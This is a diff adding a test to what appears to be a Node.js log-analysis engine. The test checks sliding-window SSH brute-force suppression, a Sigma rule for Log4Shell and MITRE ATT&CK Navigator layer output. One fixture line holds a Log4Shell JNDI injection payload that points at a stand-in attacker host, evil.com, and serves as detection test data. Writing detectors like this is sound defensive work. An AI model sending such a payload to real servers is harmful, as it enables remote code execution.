@@ -4,7 +4,28 @@ const test = require("node:test");
 const assert = require("node:assert/strict");
 const fs = require("node:fs");
 const path = require("node:path");
-const { analyzeLogs, renderIncidentHtml } = require("./engine");
+const { analyzeLogs, renderIncidentHtml, renderMitreNavigatorLayer } = require("./engine");
+
+test("sliding time-window suppresses slow dispersed SSH failures while Sigma rules & MITRE Navigator work", () => {
+  // 5 SSH failures spaced 10 minutes apart -> must NOT trigger 60s SSH-BRUTE
+  const slowLogs = [
+    "Dec 27 08:00:01 srv sshd[1]: Failed password for root from 198.51.100.88 port 1 ssh2",
+    "Dec 27 08:10:01 srv sshd[1]: Failed password for root from 198.51.100.88 port 2 ssh2",
+    "Dec 27 08:20:01 srv sshd[1]: Failed password for root from 198.51.100.88 port 3 ssh2",
+    "Dec 27 08:30:01 srv sshd[1]: Failed password for root from 198.51.100.88 port 4 ssh2",
+    "Dec 27 08:40:01 srv sshd[1]: Failed password for root from 198.51.100.88 port 5 ssh2",
+    '198.51.100.99 - - [27/Dec/2026:09:00:01 +0700] "GET /?x=${jndi:ldap://evil.com/a} HTTP/1.1" 400 10 "-" "Mozilla"',
+  ].join("\n");
+  const r = analyzeLogs(slowLogs, { bruteThreshold: 5, windowSeconds: 60 });
+  const ids = new Set(r.alerts.map((a) => a.id));
+  assert.ok(!ids.has("SSH-BRUTE"), "Dispersed SSH fails should not trigger 60s sliding-window brute-force");
+  assert.ok(ids.has("SIGMA-LOG4SHELL"), "Sigma rule should catch Log4Shell payload");
+
+  const nav = renderMitreNavigatorLayer(r);
+  assert.equal(nav.domain, "enterprise-attack");
+  assert.equal(nav.versions.layer, "4.5");
+  assert.ok(nav.techniques.some((t) => t.techniqueID === "T1190"));
+});
 
 test("detects SQLi, CMDi, LFI, XSS, Sensitive probe, Scanner, Fuzzing, and SSH Compromise on demo log", () => {
   const sample = fs.readFileSync(path.join(__dirname, "samples", "demo-attack.log"), "utf8");
